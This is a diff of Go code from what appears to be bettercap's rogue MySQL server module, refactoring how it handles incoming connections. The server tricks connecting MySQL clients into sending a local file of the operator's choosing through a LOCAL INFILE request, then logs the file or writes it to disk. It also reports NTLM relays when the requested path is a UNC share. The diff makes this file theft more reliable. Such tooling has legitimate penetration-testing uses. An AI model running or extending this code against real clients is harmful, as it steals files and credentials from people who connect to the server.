@@ -2,10 +2,9 @@ package mysql_server
 
 import (
 	"bufio"
-	"bytes"
 	"fmt"
-	"io/ioutil"
 	"net"
+	"os"
 	"strings"
 
 	"github.com/bettercap/bettercap/v2/packets"
@@ -104,80 +103,83 @@ func (mod *MySQLServer) Start() error {
 	return mod.SetRunning(true, func() {
 		mod.Info("server starting on address %s", mod.address)
 		for mod.Running() {
-			if conn, err := mod.listener.AcceptTCP(); err != nil {
-				mod.Warning("error while accepting tcp connection: %s", err)
+			conn, err := mod.listener.AcceptTCP()
+			if err != nil {
+				if mod.Running() {
+					mod.Warning("error while accepting tcp connection: %s", err)
+				}
 				continue
-			} else {
-				defer conn.Close()
-
-				// TODO: include binary support and files > 16kb
-				clientAddress := strings.Split(conn.RemoteAddr().String(), ":")[0]
-				readBuffer := make([]byte, 16384)
-				reader := bufio.NewReader(conn)
-				read := 0
-
-				mod.Info("connection from %s", clientAddress)
-
-				if _, err := conn.Write(packets.MySQLGreeting); err != nil {
-					mod.Warning("error while writing server greeting: %s", err)
-					continue
-				} else if read, err = reader.Read(readBuffer); err != nil {
-					mod.Warning("error while reading client message: %s", err)
-					continue
-				}
-
-				if read < 37 {
-					mod.Warning("client handshake too short (%d bytes)", read)
-					continue
-				}
-
-				// parse client capabilities and validate connection
-				// TODO: parse mysql connections properly and
-				//       display additional connection attributes
-				capabilities := fmt.Sprintf("%016b", (int(uint32(readBuffer[4]) | uint32(readBuffer[5])<<8)))
-				loadData := string(capabilities[8])
-				username := string(bytes.Split(readBuffer[36:], []byte{0})[0])
-
-				mod.Info("can use LOAD DATA LOCAL: %s", loadData)
-				mod.Info("login request username: %s", tui.Bold(username))
-
-				if _, err := conn.Write(packets.MySQLFirstResponseOK); err != nil {
-					mod.Warning("error while writing server first response ok: %s", err)
-					continue
-				} else if _, err := reader.Read(readBuffer); err != nil {
-					mod.Warning("error while reading client message: %s", err)
-					continue
-				} else if _, err := conn.Write(packets.MySQLGetFile(mod.infile)); err != nil {
-					mod.Warning("error while writing server get file request: %s", err)
-					continue
-				} else if read, err = reader.Read(readBuffer); err != nil {
-					mod.Warning("error while readind buffer: %s", err)
-					continue
-				}
-
-				if strings.HasPrefix(mod.infile, "\\") {
-					mod.Info("NTLM from '%s' relayed to %s", clientAddress, mod.infile)
-				} else if fileSize := read - 9; fileSize < 4 {
-					mod.Warning("unexpected buffer size %d", read)
-				} else {
-					mod.Info("read file ( %s ) is %d bytes", mod.infile, fileSize)
-
-					fileData := readBuffer[4 : read-4]
-
-					if mod.outfile == "" {
-						mod.Info("\n%s", string(fileData))
-					} else {
-						mod.Info("saving to %s ...", mod.outfile)
-						if err := ioutil.WriteFile(mod.outfile, fileData, 0755); err != nil {
-							mod.Warning("error while saving the file: %s", err)
-						}
-					}
-				}
-
-				conn.Write(packets.MySQLSecondResponseOK)
+			}
+			if err := mod.handleConnection(conn); err != nil {
+				mod.Warning("%s", err)
 			}
 		}
 	})
+}
+
+func (mod *MySQLServer) handleConnection(conn net.Conn) error {
+	defer conn.Close()
+
+	clientAddress := strings.Split(conn.RemoteAddr().String(), ":")[0]
+	mod.Info("connection from %s", clientAddress)
+
+	if err := writeAll(conn, packets.MySQLGreeting); err != nil {
+		return fmt.Errorf("error while writing server greeting: %s", err)
+	}
+
+	reader := bufio.NewReader(conn)
+	handshake, _, err := readMySQLPacket(reader)
+	if err != nil {
+		return fmt.Errorf("error while reading client message: %s", err)
+	}
+	username, loadData, err := parseClientHandshake(handshake)
+	if err != nil {
+		return err
+	}
+
+	mod.Info("can use LOAD DATA LOCAL: %t", loadData)
+	mod.Info("login request username: %s", tui.Bold(username))
+
+	if err := writeAll(conn, packets.MySQLFirstResponseOK); err != nil {
+		return fmt.Errorf("error while writing server first response ok: %s", err)
+	}
+	// Consume the client's authentication completion / first query packet
+	// before answering it with our LOCAL INFILE request.
+	if _, _, err := readMySQLPacket(reader); err != nil {
+		return fmt.Errorf("error while reading client message: %s", err)
+	}
+	if err := writeAll(conn, packets.MySQLGetFile(mod.infile)); err != nil {
+		return fmt.Errorf("error while writing server get file request: %s", err)
+	}
+
+	fileData, lastSeq, refused, clientErr, err := readLocalInfileResponse(reader)
+	if err != nil {
+		return fmt.Errorf("error while reading client response: %s", err)
+	}
+
+	if strings.HasPrefix(mod.infile, "\\") {
+		mod.Info("NTLM from '%s' relayed to %s", clientAddress, mod.infile)
+	} else if refused {
+		if clientErr != "" {
+			return fmt.Errorf("client refused LOCAL INFILE request for %s: %s", mod.infile, strings.TrimSpace(clientErr))
+		}
+		return fmt.Errorf("client sent no data for %s (LOCAL INFILE is disabled on the client, use --local-infile=1, or the file is empty/unreadable)", mod.infile)
+	} else {
+		mod.Info("read file ( %s ) is %d bytes", mod.infile, len(fileData))
+		if mod.outfile == "" {
+			mod.Info("\n%s", string(fileData))
+		} else {
+			mod.Info("saving to %s ...", mod.outfile)
+			if err := os.WriteFile(mod.outfile, fileData, 0755); err != nil {
+				return fmt.Errorf("error while saving the file: %s", err)
+			}
+		}
+	}
+
+	if err := writeAll(conn, mysqlOKPacket(lastSeq+1)); err != nil {
+		return fmt.Errorf("error while writing server second response ok: %s", err)
+	}
+	return nil
 }
 
 func (mod *MySQLServer) Stop() error {
